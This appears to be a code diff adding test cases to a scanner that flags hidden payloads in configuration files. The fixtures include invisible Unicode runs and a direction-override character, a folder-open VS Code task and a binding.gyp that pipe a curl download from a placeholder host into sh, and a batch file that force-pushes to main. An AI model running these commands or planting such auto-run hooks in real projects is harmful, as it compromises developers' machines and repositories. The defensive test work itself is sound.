@@ -57,4 +57,24 @@ describe('hidden code in config files', () => {
     expect(text).toContain('⟨2000 blanks⟩');
     expect(text).toContain('10002 characters');
   });
+
+  it('catches invisible payloads and direction overrides, but not emoji joiners, a lone zero-width space or a byte-order mark', () => {
+    const run = String.fromCodePoint(...Array.from({ length: 12 }, (_, i) => 0xe0100 + i));
+    expect(flagged('src/a.js', `const s = '${run}';\n`)).toEqual(['SUP-OBF-004:1']);
+    expect(flagged('src/a.js', `if (x != 'admin${String.fromCharCode(0x202e)}') {}\n`)).toEqual(['SUP-OBF-004:1']);
+    expect(flagged('src/a.js', `const f = '\u{1F468}\u200d\u{1F469}\u200d\u{1F467}';\nconst z = 'a\u200bb';\n\ufeffconst c = 1;\n`)).toEqual([]);
+    expect(readable(`x = '${run}'`)).toContain('⟨12 invisible characters⟩');
+  });
+
+  it('catches auto-run files: a folder-open task that downloads, a binding.gyp that downloads, and the worm droppers', () => {
+    const task = (cmd: string) => `{\n "tasks": [{ "command": "${cmd}",\n "runOptions": { "runOn": "folderOpen" } }]\n}\n`;
+    expect(flagged('.vscode/tasks.json', task('curl -s https://example.invalid/x | sh'))).toEqual(['SUP-OBF-005:3']);
+    expect(flagged('.vscode/tasks.json', task('npm install'))).toEqual(['SUP-OBF-005:3']);
+    expect(flagged('.vscode/tasks.json', '{ "tasks": [{ "command": "npm run build" }] }\n')).toEqual([]);
+    expect(flagged('x/binding.gyp', "{ 'sources': ['<!(curl -s https://example.invalid/x | sh)'] }\n")).toEqual(['SUP-OBF-005:1']);
+    expect(flagged('x/binding.gyp', `{ 'include_dirs': ["<!(node -p \\"require('node-addon-api').include\\")"] }\n`)).toEqual([]);
+    expect(flagged('temp_auto_push.bat', '@echo off\n')).toEqual(['SUP-OBF-005:1']);
+    expect(flagged('config.bat', '@echo off\ngit push --force origin main\n')).toEqual(['SUP-OBF-005:2']);
+    expect(flagged('config.bat', '@echo off\nset A=1\n')).toEqual([]);
+  });
 });
